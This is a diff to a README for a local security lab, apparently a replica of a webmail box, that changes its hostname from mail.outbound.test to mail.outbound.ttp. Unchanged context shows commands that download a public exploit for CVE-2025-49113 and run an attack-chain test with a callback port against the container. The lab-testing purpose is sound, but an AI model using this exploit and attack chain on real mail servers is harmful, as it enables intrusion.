@@ -49,7 +49,7 @@ From the repository root:
     docker build --pull -t ttp-outbound:local -f labs/outbound/Dockerfile labs/outbound
     docker run --rm -d --name outbound -p 127.0.0.1:8080:80 -p 127.0.0.1:2222:22 ttp-outbound:local
 
-Add 127.0.0.1 mail.outbound.test to the local hosts file and browse to http://mail.outbound.test:8080/. The initial Webmail account is tyler; its password is provided in the Challenge.
+Add 127.0.0.1 mail.outbound.ttp to the local hosts file and browse to http://mail.outbound.ttp:8080/. The initial Webmail account is tyler; its password is provided in the Challenge.
 
 ## Required CI acceptance
 
@@ -96,12 +96,12 @@ Start the disposable target with a host callback route:
       --add-host=host.docker.internal:host-gateway \
       -p 127.0.0.1:8080:80 -p 127.0.0.1:2222:22 \
       ttp-outbound:local
-    sudo sh -c 'echo "127.0.0.1 mail.outbound.test" >> /etc/hosts'
+    sudo sh -c 'echo "127.0.0.1 mail.outbound.ttp" >> /etc/hosts'
     curl -fsSLo /tmp/CVE-2025-49113.php \
       https://raw.githubusercontent.com/hakaioffsec/CVE-2025-49113-exploit/ab06610d71c422baf52610387a61f5d48ab36ccb/CVE-2025-49113.php
     php -l /tmp/CVE-2025-49113.php
     /tmp/outbound-venv/bin/python labs/outbound/tests/attack_chain.py \
-      --base-url http://mail.outbound.test:8080 \
+      --base-url http://mail.outbound.ttp:8080 \
       --poc /tmp/CVE-2025-49113.php \
       --callback-port 18081 --ssh-port 2222
 
